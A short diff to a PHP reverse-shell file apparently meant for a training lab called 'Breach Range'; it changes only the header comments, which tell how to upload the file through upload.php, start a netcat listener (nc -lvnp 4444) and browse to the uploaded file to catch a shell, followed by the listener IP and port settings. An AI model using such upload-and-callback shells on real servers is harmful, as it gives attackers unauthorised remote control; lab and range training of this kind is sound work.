@@ -1,7 +1,7 @@
 <?php
-// LAB REVERSE SHELL for the Breach Range only. Edit $ip/$port to your listener,
+// REVERSE SHELL for the Breach Range only. Edit $ip/$port to your listener,
 // upload via upload.php, start a listener (nc -lvnp 4444), then browse to
-// /uploads/revshell.php to catch the shell. Isolated lab use only.
+// /uploads/revshell.php to catch the shell. Authorised range use only.
 set_time_limit(0);
 $ip   = '127.0.0.1';   // <-- your listener IP (the host running netcat)
 $port = 4444;          // <-- your listener port
